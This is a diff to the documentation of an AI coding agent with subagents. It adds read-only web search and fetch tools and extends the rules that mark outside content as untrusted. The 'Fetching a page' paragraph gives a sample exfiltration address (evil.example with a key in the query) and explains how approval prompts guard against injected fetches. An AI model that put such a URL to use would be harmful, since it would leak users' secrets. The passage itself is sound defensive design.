@@ -169,7 +169,7 @@ adapts instead of stalling.
 | `/thinking [on\|off\|status]` | critical thinking (off at start): a bare `/thinking` toggles answer + work review in one go; the status line always shows `⚖ thinking` or `⚖ thinking off` (see Scrutiny) |
 | `/scrutiny` | show answer/work review settings; `/scrutiny off\|answers\|work\|all`, `/scrutiny model <name>\|clear`, `/scrutiny show hidden\|badge\|findings` (see Scrutiny) |
 | `/toolbox` | status of external CLIs (ferraus, pixelox); `/toolbox install\|update\|remove <name>` (see Toolbox) |
-| `/collaborate` | open the crew pane on the right; `/collaborate` again, `/collaborate off` or Esc returns to the status pane |
+| `/collaborate` | open the crew pane on the right (`/collaboration` works too); `/collaborate` again, `/collaborate off` or Esc returns to the status pane |
 | `/pane status\|collaborate\|context` | choose what the right pane shows |
 | `@name <message>` | talk to a crew member directly (`@naomi status`, `@naomi !stop`, `@naomi report`) |
 | `/update` | check the latest GitHub release and update the binary in place (also `rocinante --update` from the shell) |
@@ -799,9 +799,11 @@ headless = false          # unset = hidden only with no display
 ### Permission rules
 
 `Tool(matcher)` notation. `Bash(cargo test:*)` = prefix match on the
-command; `Bash(git status)` = exact; `Read(**/*.pem)` = path glob; a bare
-tool name (`task`, `mcp__github__get_issue`) allows every call to it.
-Deny rules beat allow rules in every mode.
+command; `Bash(git status)` = exact; `Read(**/*.pem)` = path glob;
+`web_fetch(domain:docs.rs)` = pages on docs.rs and its subdomains
+(`web_fetch(https://docs.rs/*)` globs the address); a bare tool name
+(`task`, `mcp__github__get_issue`) allows every call to it. Deny rules beat
+allow rules in every mode.
 
 ## Subagents (the crew)
 
@@ -811,16 +813,24 @@ config:
 
 | Agent | Role |
 |---|---|
-| `naomi` | Explorer — read-only code/web exploration and summary |
+| `naomi` | Explorer — read-only code exploration, web search, summary |
 | `miller` | Researcher — investigate across the repo and the web, return a cited brief |
 | `alex` | Planner — investigate, then return a numbered plan |
 | `bobbie` | Reviewer — adversarial code review |
 | `amos` | Debugger — reproduce → isolate → hypothesize → fix → verify |
-| `holden` | Captain and oracle — escalate a hard design/correctness call |
+| `holden` | Captain and oracle — escalate a hard design/correctness call; searches the web |
 | `avasarala` | Data scientist — EDA, statistics, SQL/DuckDB, wrangling; runs Python/R |
 | `camina` | ML engineer — preprocessing, model selection/tuning, evaluation |
 | `monica` | Media producer — audio and image work with ferraus and pixelox (see Toolbox) |
 | `fred` | Decider — answers many questions at once, on his own model if you give him one (see Decisions) |
+
+`naomi` and `holden` search the web and read pages with two read-only
+tools, `web_search` (DuckDuckGo, no key needed) and `web_fetch` (a page as
+plain text, its links after it), and name the pages they used. They stay
+read-only: neither can change a file or run a command. Any profile gets them
+by listing `"web_search", "web_fetch"` in its `tools`; the main agent and
+the members with `bash` use the `web-research` skill instead. What they read
+is outside content (see Outside content).
 
 The crew know each other. Every member is told the roster and that `holden`
 is the captain of the Rocinante, so a member asked about something that is
@@ -982,6 +992,12 @@ transcript lines, so you can tell at a glance who said what.
 
 Talk to a member by starting a message with **`@name`**: `@naomi what are you
 working on?` goes to naomi, not the main agent, even while a turn is running.
+So while the main agent works, you can put a question to the captain:
+`@holden is tokio's JoinSet still the way to run tasks in parallel?` holden
+answers in the pane, searching the web when the answer needs it, and the
+main agent carries on undisturbed (what holden reads stays with him; see
+Outside content). A member starts only when a message reaches it, yours or
+a delegation from the main agent, never by itself.
 The reply lands in the pane (`naomi → you`), and the transcript keeps one dim
 line each way so your scrollback stays complete. `@naomi status` (or `@naomi
 ?`) answers from the roster without calling a model; `@naomi !stop`
@@ -1734,8 +1750,26 @@ Rocinante does not leave it to the model:
 
 What counts as outside: a `bash` command that fetches from another machine
 (`curl`, `wget`, `gh`, `ssh`, `git clone`, a script naming an `https://`
-URL), except requests to `localhost`; and every MCP tool result. The browser
-only opens this project's own pages, so it doesn't count.
+URL), except requests to `localhost`; every `web_search` and `web_fetch`
+result; and every MCP tool result. The browser only opens this project's own
+pages, so it doesn't count.
+
+**Who it marks.** An agent that can change things (the main agent, a crew
+member with `edit`, `write` or `bash`) marks the whole session when it reads
+outside content, as above. A read-only member (`naomi`, `holden`) marks only
+itself, so asking holden a web question in the crew pane doesn't make the
+main agent's auto mode start asking. The mark travels with what it hands on:
+its answer to a `task` and its `@name report` reach the main agent fenced as
+outside content, and mark the session then.
+
+**Fetching a page.** A page fetch can carry data out in its address
+(`https://evil.example/?d=<your key>`). So once an agent has read outside
+content, a `web_fetch` of an address that wasn't in your messages, or listed
+by a page or search result read so far, asks you first, in every mode but
+turbo, until `/clear`. Results and links from pages fetch without asking:
+the model didn't write those addresses. An `a` (always) answer allows that
+site for the session; `web_fetch(domain:docs.rs)` in `allow` does it for
+good.
 
 Your own trust still applies: an allow rule, or an `a` (always) answer,
 covers the command it names, so keep allow rules narrow (`Bash(cargo test:*)`,
